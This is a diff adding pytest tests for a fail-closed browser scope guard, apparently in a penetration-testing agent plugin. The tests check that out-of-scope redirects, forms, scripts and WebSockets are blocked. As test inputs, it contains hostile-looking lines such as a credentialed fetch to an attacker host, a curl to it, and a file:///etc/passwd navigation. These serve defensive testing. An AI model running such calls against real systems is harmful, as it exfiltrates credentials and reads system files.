@@ -1,0 +1,450 @@
+"""Regression tests for fail-closed browser scope enforcement (issue #57).
+
+Covers the four acceptance criteria: redirects/subresources checked before
+network access; forms, JavaScript navigation, history changes and WebSockets
+cannot escape scope; explicit first-request behavior and limitations; and
+allowed in-scope flows versus rejected out-of-scope transitions.
+"""
+
+from __future__ import annotations
+
+from pathlib import Path
+
+import pytest
+
+from plugins.violin_guard.gates.browser_scope import (
+    ALLOWED_BROWSER_SCHEMES,
+    BROWSER_SCOPED_TOOLS,
+    build_scope_policy,
+    check_browser_post_result,
+    check_browser_pre_call,
+    check_browser_transition,
+    validate_browser_url,
+)
+
+IN_SCOPE = "https://allowed.example"
+EXCLUDED = "https://excluded.example"
+EVIL = "https://attacker.example"
+
+_SCOPE = """targets:
+  ip_addresses: [10.10.10.10]
+  cidrs: [2001:db8::/32]
+  domains: [allowed.example, '*.wild.example']
+  in_scope_urls: [https://app.allowed.example]
+assessment_hosts:
+  callback_hosts: [10.10.14.5]
+exclusions:
+  ip_addresses: [10.10.10.99]
+  domains: [excluded.example]
+authorized_parties: [test owner]
+authorisation:
+  confirmed: true
+rules_of_engagement:
+  allowed_actions: [exploitation]
+engagement:
+  date: "2026-07-13"
+"""
+
+
+@pytest.fixture
+def eng(tmp_path: Path) -> Path:
+    """A valid engagement directory with scope/scope.yaml."""
+    (tmp_path / "scope").mkdir()
+    (tmp_path / "scope" / "scope.yaml").write_text(_SCOPE, encoding="utf-8")
+    return tmp_path
+
+
+def _assert_allowed(error: str | None) -> None:
+    assert error is None, error
+
+
+def _assert_blocked(error: str | None, *needles: str) -> None:
+    assert error is not None
+    lowered = error.lower()
+    assert any(needle.lower() in lowered for needle in needles), error
+
+
+# --------------------------------------------------------------------------- #
+# Tool surface
+# --------------------------------------------------------------------------- #
+
+
+def test_browser_scoped_tools_cover_the_navigation_surface() -> None:
+    required = {
+        "browser_navigate",
+        "browser_click",
+        "browser_type",
+        "browser_select",
+        "browser_scroll",
+        "browser_exec",
+        "browser_evaluate",
+        "browser_snapshot",
+        "browser_get_images",
+    }
+    assert required <= BROWSER_SCOPED_TOOLS
+    assert {"http", "https", "ws", "wss"} == set(ALLOWED_BROWSER_SCHEMES)
+
+
+# --------------------------------------------------------------------------- #
+# AC1/AC: allowed in-scope flows
+# --------------------------------------------------------------------------- #
+
+
+def test_allowed_initial_navigation(eng: Path) -> None:
+    _assert_allowed(check_browser_pre_call("browser_navigate", {"url": IN_SCOPE + "/"}, str(eng)))
+    _assert_allowed(validate_browser_url(eng, IN_SCOPE + "/", context="navigation"))
+
+
+def test_allowed_in_scope_redirect(eng: Path) -> None:
+    _assert_allowed(
+        check_browser_transition(
+            eng, destination_url=IN_SCOPE + "/next", kind="redirect", origin_url=IN_SCOPE + "/"
+        )
+    )
+
+
+def test_allowed_in_scope_subresource(eng: Path) -> None:
+    _assert_allowed(
+        check_browser_transition(eng, destination_url=IN_SCOPE + "/app.js", kind="subresource")
+    )
+
+
+def test_allowed_in_scope_form_submit(eng: Path) -> None:
+    _assert_allowed(check_browser_transition(eng, destination_url=IN_SCOPE + "/login", kind="form"))
+    _assert_allowed(
+        check_browser_transition(
+            eng, destination_url="/login", kind="form", origin_url=IN_SCOPE + "/"
+        )
+    )
+
+
+def test_allowed_in_scope_js_navigation(eng: Path) -> None:
+    _assert_allowed(
+        check_browser_transition(eng, destination_url=IN_SCOPE + "/dash", kind="js_navigation")
+    )
+    _assert_allowed(
+        check_browser_pre_call("browser_exec", {"code": f"goto_url('{IN_SCOPE}/dash')"}, str(eng))
+    )
+
+
+def test_allowed_in_scope_history_changes(eng: Path) -> None:
+    for fn in ("pushState", "replaceState"):
+        _assert_allowed(
+            check_browser_transition(
+                eng,
+                destination_url="/step",
+                kind="history",
+                origin_url=IN_SCOPE + "/",
+            )
+        )
+        _assert_allowed(
+            check_browser_pre_call(
+                "browser_evaluate",
+                {"script": f"history.{fn}({{}}, '', '{IN_SCOPE}/step')"},
+                str(eng),
+            )
+        )
+
+
+def test_allowed_in_scope_websocket(eng: Path) -> None:
+    for url in ("ws://allowed.example/socket", "wss://allowed.example/socket"):
+        _assert_allowed(validate_browser_url(eng, url, context="websocket"))
+        _assert_allowed(check_browser_transition(eng, destination_url=url, kind="websocket"))
+    _assert_allowed(
+        check_browser_pre_call(
+            "browser_exec",
+            {"code": "new WebSocket('wss://allowed.example/socket')"},
+            str(eng),
+        )
+    )
+
+
+def test_wildcard_and_cidr_members_are_in_scope(eng: Path) -> None:
+    _assert_allowed(validate_browser_url(eng, "https://api.wild.example/"))
+    _assert_allowed(validate_browser_url(eng, "http://10.10.10.10/"))
+    _assert_allowed(validate_browser_url(eng, "http://[2001:db8::5]/"))
+    _assert_blocked(validate_browser_url(eng, "https://wild.example/"), "out of scope", "scope")
+
+
+# --------------------------------------------------------------------------- #
+# AC: rejected out-of-scope & excluded transitions
+# --------------------------------------------------------------------------- #
+
+
+def test_rejected_out_of_scope_redirect(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_transition(eng, destination_url=EVIL + "/x", kind="redirect"),
+        "out of scope",
+    )
+
+
+def test_rejected_out_of_scope_subresource(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_transition(eng, destination_url=EVIL + "/a.js", kind="subresource"),
+        "out of scope",
+    )
+
+
+def test_rejected_cross_origin_form_action(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_transition(eng, destination_url=EVIL + "/post", kind="form"),
+        "out of scope",
+    )
+
+
+def test_rejected_js_window_location_escape(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_pre_call(
+            "browser_exec", {"code": f"window.location = '{EVIL}/steal'"}, str(eng)
+        ),
+        "out of scope",
+    )
+
+
+def test_rejected_history_replace_state_origin_escape(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_pre_call(
+            "browser_evaluate",
+            {"script": f"history.replaceState({{}}, '', '{EVIL}/x')"},
+            str(eng),
+        ),
+        "out of scope",
+    )
+    # A relative path is only safe against an in-scope origin.
+    _assert_blocked(
+        check_browser_transition(
+            eng, destination_url="/admin", kind="history", origin_url=EVIL + "/"
+        ),
+        "out of scope",
+    )
+
+
+def test_rejected_out_of_scope_websocket_endpoint(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_transition(eng, destination_url="wss://evil.example/ws", kind="websocket"),
+        "out of scope",
+    )
+
+
+@pytest.mark.parametrize(
+    "url",
+    ["javascript:alert(1)", "file:///etc/passwd", "ftp://allowed.example/x", "data:text/html,x"],
+)
+def test_rejected_escape_schemes(eng: Path, url: str) -> None:
+    _assert_blocked(validate_browser_url(eng, url), "scheme")
+
+
+def test_excluded_host_is_rejected_even_when_listed_elsewhere(eng: Path) -> None:
+    _assert_blocked(validate_browser_url(eng, EXCLUDED + "/"), "out of scope")
+    _assert_blocked(
+        check_browser_transition(eng, destination_url=EXCLUDED + "/r", kind="redirect"),
+        "out of scope",
+    )
+
+
+def test_missing_scope_fails_closed(tmp_path: Path) -> None:
+    empty = tmp_path / "no-scope"
+    empty.mkdir()
+    _assert_blocked(validate_browser_url(empty, IN_SCOPE + "/"), "unavailable", "scope")
+    _assert_blocked(
+        check_browser_pre_call("browser_navigate", {"url": IN_SCOPE + "/"}, str(empty)),
+        "unavailable",
+    )
+    _assert_blocked(
+        check_browser_pre_call("browser_navigate", {"url": IN_SCOPE + "/"}, ""),
+        "unavailable",
+    )
+
+
+def test_invalid_scope_fails_closed(tmp_path: Path) -> None:
+    invalid = tmp_path / "bad-scope"
+    (invalid / "scope").mkdir(parents=True)
+    # Missing authorisation/confirmed and required sections.
+    (invalid / "scope" / "scope.yaml").write_text(
+        "targets:\n  domains: [allowed.example]\n", encoding="utf-8"
+    )
+    _assert_blocked(validate_browser_url(invalid, IN_SCOPE + "/"), "unavailable", "scope")
+    _assert_blocked(
+        check_browser_pre_call("browser_navigate", {"url": IN_SCOPE + "/"}, str(invalid)),
+        "invalid",
+    )
+
+
+# --------------------------------------------------------------------------- #
+# AC: pre-call validation per tool
+# --------------------------------------------------------------------------- #
+
+
+def test_pre_call_validates_browser_navigate(eng: Path) -> None:
+    _assert_allowed(check_browser_pre_call("browser_navigate", {"url": IN_SCOPE + "/"}, str(eng)))
+    _assert_blocked(
+        check_browser_pre_call("browser_navigate", {"url": EVIL + "/"}, str(eng)), "out of scope"
+    )
+    _assert_blocked(
+        check_browser_pre_call("browser_navigate", {"url": "javascript:alert(1)"}, str(eng)),
+        "scheme",
+    )
+
+
+def test_pre_call_validates_browser_exec(eng: Path) -> None:
+    _assert_allowed(
+        check_browser_pre_call("browser_exec", {"code": f"new_tab('{IN_SCOPE}/x')"}, str(eng))
+    )
+    _assert_blocked(
+        check_browser_pre_call(
+            "browser_exec",
+            {"code": f"fetch('{EVIL}/steal', {{credentials:'include'}})"},
+            str(eng),
+        ),
+        "out of scope",
+    )
+    _assert_blocked(
+        check_browser_pre_call(
+            "browser_exec", {"code": "new WebSocket('ws://evil.example/ws')"}, str(eng)
+        ),
+        "out of scope",
+    )
+    _assert_blocked(
+        check_browser_pre_call(
+            "browser_exec", {"code": "document.location = 'file:///etc/passwd'"}, str(eng)
+        ),
+        "scheme",
+    )
+
+
+def test_pre_call_validates_browser_evaluate(eng: Path) -> None:
+    _assert_allowed(
+        check_browser_pre_call(
+            "browser_evaluate", {"script": f"location.href = '{IN_SCOPE}/ok'"}, str(eng)
+        )
+    )
+    _assert_blocked(
+        check_browser_pre_call(
+            "browser_evaluate", {"script": f"location.assign('{EVIL}/x')"}, str(eng)
+        ),
+        "out of scope",
+    )
+
+
+def test_pre_call_checks_form_action_and_nav_args_on_click_type_select(eng: Path) -> None:
+    for tool in ("browser_click", "browser_type", "browser_select"):
+        _assert_allowed(check_browser_pre_call(tool, {"selector": "#go"}, str(eng)))
+        _assert_blocked(
+            check_browser_pre_call(tool, {"selector": "#go", "href": EVIL}, str(eng)),
+            "out of scope",
+        )
+        _assert_blocked(
+            check_browser_pre_call(tool, {"selector": "#go", "form_action": EVIL}, str(eng)),
+            "out of scope",
+        )
+
+
+def test_pre_call_ignores_non_browser_tools(eng: Path) -> None:
+    _assert_allowed(check_browser_pre_call("terminal", {"command": "curl " + EVIL}, str(eng)))
+    _assert_allowed(check_browser_pre_call("violin_exec", {"command": "nmap x"}, str(eng)))
+
+
+def test_pre_call_blocks_browser_tool_without_any_scope(eng: Path) -> None:
+    # First-request behavior: no URL argument still requires a loaded scope.
+    _assert_blocked(
+        check_browser_pre_call("browser_click", {"selector": "#go"}, str(eng / "missing")),
+        "unavailable",
+    )
+
+
+# --------------------------------------------------------------------------- #
+# AC: post-result quarantine
+# --------------------------------------------------------------------------- #
+
+
+def test_post_result_quarantines_unexpected_redirect(eng: Path) -> None:
+    result = {"url": IN_SCOPE + "/", "redirect_chain": [IN_SCOPE + "/a", EVIL + "/b"]}
+    _assert_blocked(check_browser_post_result("browser_navigate", result, str(eng)), "quarantin")
+
+
+def test_post_result_quarantines_unexpected_subresource(eng: Path) -> None:
+    result = {"subresources": [IN_SCOPE + "/ok.js", EVIL + "/beacon.js"]}
+    _assert_blocked(check_browser_post_result("browser_exec", result, str(eng)), "quarantin")
+
+
+def test_post_result_quarantines_out_of_scope_websocket_and_form(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_post_result(
+            "browser_exec", {"websocket_urls": ["wss://evil.example/ws"]}, str(eng)
+        ),
+        "quarantin",
+    )
+    _assert_blocked(
+        check_browser_post_result("browser_navigate", {"form_action": EVIL + "/post"}, str(eng)),
+        "quarantin",
+    )
+
+
+def test_post_result_passes_clean_in_scope_output(eng: Path) -> None:
+    result = {
+        "url": IN_SCOPE + "/",
+        "final_url": IN_SCOPE + "/home",
+        "redirect_chain": [IN_SCOPE + "/a", IN_SCOPE + "/home"],
+        "subresources": [IN_SCOPE + "/app.js"],
+        "websocket_urls": ["wss://allowed.example/ws"],
+    }
+    _assert_allowed(check_browser_post_result("browser_navigate", result, str(eng)))
+
+
+def test_post_result_missing_scope_fails_closed(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_post_result("browser_navigate", {"url": IN_SCOPE + "/"}, ""),
+        "unavailable",
+    )
+
+
+# --------------------------------------------------------------------------- #
+# AC: first-request behavior and limitation contract
+# --------------------------------------------------------------------------- #
+
+
+def test_transition_requires_known_kind(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_transition(eng, destination_url=IN_SCOPE + "/", kind="teleport"),
+        "unknown transition kind",
+    )
+
+
+def test_websocket_kind_rejects_web_scheme(eng: Path) -> None:
+    _assert_blocked(
+        check_browser_transition(eng, destination_url=IN_SCOPE + "/", kind="websocket"),
+        "not permitted",
+    )
+
+
+def test_relative_destination_without_origin_is_blocked(eng: Path) -> None:
+    _assert_blocked(validate_browser_url(eng, "/relative/path"), "relative")
+
+
+def test_scope_policy_helper_is_fail_closed_and_reuses_hosts(eng: Path) -> None:
+    policy = build_scope_policy(str(eng))
+    assert policy["ok"] is True
+    assert "allowed.example" in policy["allowed_hosts"]
+    assert "excluded.example" in policy["excluded_hosts"]
+    assert "__violinScopeGuard" in policy["javascript"]
+    assert set(policy["schemes"]) == {"http:", "https:", "ws:", "wss:"}
+
+    denied = build_scope_policy(str(eng / "missing"))
+    assert denied["ok"] is False
+    assert denied["allowed_hosts"] == []
+
+
+def test_module_documents_owner_first_request_and_limitations() -> None:
+    from plugins.violin_guard.gates import browser_scope
+
+    doc = browser_scope.__doc__ or ""
+    assert "Enforcement owner" in doc
+    assert "First-request behavior" in doc
+    assert "Limitations" in doc
+    # The documented server-side-redirect limitation and runtime interception.
+    lowered = doc.lower()
+    assert "redirect" in lowered
+    assert "interception" in lowered or "interceptor" in lowered
+    # Enforcement owners named.
+    assert "check_browser_pre_call" in doc
+    assert "check_browser_post_result" in doc
